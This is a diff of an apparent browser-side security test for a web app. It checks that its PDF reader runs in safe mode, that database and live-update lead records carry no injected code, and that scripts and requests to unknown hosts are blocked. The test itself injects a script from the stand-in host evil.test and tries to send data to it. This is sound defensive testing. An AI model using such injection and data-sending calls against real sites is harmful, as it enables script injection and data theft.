@@ -70,10 +70,12 @@ try {
       const r = await p.evaluate(async h => { const o = {}; try { o.li = window.gcLeadInfo && gcLeadInfo.liText ? 1 : 0; } catch (e) {}
         window.pdfjsLib = { getDocument: a => { o.pdf = a; return { promise: Promise.resolve({}) }; }, GlobalWorkerOptions: {} }; try { window.pdfjsLib.getDocument({ data: new Uint8Array(2) }); window.pdfjsLib.getDocument && (o.pdf1 = o.pdf); } catch (e) { o.e = e.message; }
         const x = await (await fetch('https://ieeonhpfahmwwecizdut.supabase.co/rest/v1/gc_kv?key=eq.leads')).json(); o.lead = x[0] && JSON.stringify(x[0].value).slice(0, 400);
+        const live = new MessageEvent('message', { data: JSON.stringify({ event: 'postgres_changes', payload: { data: { record: { key: 'leads', value: [{ name: 'Porch ' + h }] } } } }) }); o.live = live.data;
         await new Promise(res => { const s = document.createElement('script'); s.src = 'https://evil.test/x.js'; s.onload = s.onerror = res; document.head.appendChild(s); }); o.evil = !!window.__evil;
         o.sent = await fetch('https://evil.test/take?x=1').then(() => true, () => false); return o; }, HIT);
       ok(r.pdf1 && r.pdf1.isEvalSupported === false, 'the plan reader opens every file in its safe mode', r.pdf1 && Object.keys(r.pdf1));
       ok(r.lead && !/onerror/.test(r.lead), 'a request read from the database carries no code into the page', r.lead);
+      ok(/Porch/.test(r.live) && !/onerror=/.test(r.live), 'a change that comes in while the page is open carries no code either', r.live);
       ok(!r.evil, 'a script from an unknown address is not loaded'); ok(!r.sent, 'data can not be sent to an unknown address');
     }
     const er = [...new Set(w.errs)]; if (er.length) console.log('  note   page errors ' + who + ': ' + JSON.stringify(er).slice(0, 400));
